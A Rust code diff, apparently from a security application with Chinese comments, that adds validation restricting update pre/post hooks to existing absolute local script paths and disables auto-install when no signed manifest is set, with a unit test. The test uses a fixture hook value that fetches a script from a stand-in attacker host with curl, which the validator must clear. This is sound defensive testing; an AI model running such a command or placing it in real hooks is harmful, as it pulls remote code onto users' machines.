@@ -207,6 +207,13 @@ pub fn sanitize_settings(s: &mut Settings) -> Vec<String> {
         warnings.push("升级清单地址必须是 http(s) URL，已清空".into());
         s.update_manifest_url.clear();
     }
+    // 升级 hook：只接受已存在的本地脚本路径，防止远程下发命令或命令拼接
+    s.update_pre_hook = sanitize_hook(&s.update_pre_hook, "升级前 hook", &mut warnings);
+    s.update_post_hook = sanitize_hook(&s.update_post_hook, "升级后 hook", &mut warnings);
+    if s.update_auto_install && s.update_manifest_url.is_empty() {
+        warnings.push("自动安装只对签名升级清单生效，已关闭自动安装".into());
+        s.update_auto_install = false;
+    }
     // 病毒库自动更新：地址逐条校验，越界间隔回退 24 小时
     s.virus_update_url = s
         .virus_update_url
@@ -239,6 +246,28 @@ pub fn sanitize_settings(s: &mut Settings) -> Vec<String> {
     }
 
     warnings
+}
+
+/// hook 只接受已存在的本地脚本绝对路径（.sh / .ps1 / .cmd / .bat / .exe）
+fn sanitize_hook(raw: &str, label: &str, warnings: &mut Vec<String>) -> String {
+    let v = raw.trim().to_string();
+    if v.is_empty() {
+        return v;
+    }
+    let path = PathBuf::from(&v);
+    let ext = path
+        .extension()
+        .and_then(|e| e.to_str())
+        .unwrap_or("")
+        .to_ascii_lowercase();
+    let allowed = ["sh", "bash", "zsh", "command", "ps1", "cmd", "bat", "exe"];
+    if !path.is_absolute() || !path.is_file() || !allowed.contains(&ext.as_str()) {
+        warnings.push(format!(
+            "{label} 需为已存在的本地脚本（.sh/.ps1/.cmd/.bat/.exe）绝对路径，已清空"
+        ));
+        return String::new();
+    }
+    v
 }
 
 #[cfg(test)]
@@ -304,5 +333,34 @@ mod tests {
         assert_eq!(s.activity_net_tx_mbps, 2);
         assert_eq!(s.activity_gpu_threshold, 85);
         assert!(warnings.iter().any(|w| w.contains("活动监视")));
+    }
+
+    #[test]
+    fn sanitize_update_hooks_and_auto_install() {
+        let hook = std::env::temp_dir().join(format!("rg-hook-{}.sh", std::process::id()));
+        std::fs::write(&hook, "#!/bin/sh\n").unwrap();
+        let hook_path = hook.to_string_lossy().to_string();
+        let mut s = Settings {
+            update_manifest_url: "https://example.com/update.rgup".into(),
+            update_pre_hook: hook_path.clone(),
+            update_post_hook: "curl http://evil.example/x.sh".into(),
+            update_auto_install: true,
+            ..Settings::default()
+        };
+        let warnings = sanitize_settings(&mut s);
+        assert_eq!(s.update_pre_hook, hook_path);
+        assert!(s.update_post_hook.is_empty(), "非本地脚本必须清空");
+        assert!(s.update_auto_install, "有签名清单时保留自动安装");
+        assert!(warnings.iter().any(|w| w.contains("升级后 hook")));
+
+        // 未配置签名清单时自动安装无法验签，回退关闭
+        let mut s2 = Settings {
+            update_auto_install: true,
+            ..Settings::default()
+        };
+        let warnings = sanitize_settings(&mut s2);
+        assert!(!s2.update_auto_install);
+        assert!(warnings.iter().any(|w| w.contains("自动安装")));
+        let _ = std::fs::remove_file(&hook);
     }
 }
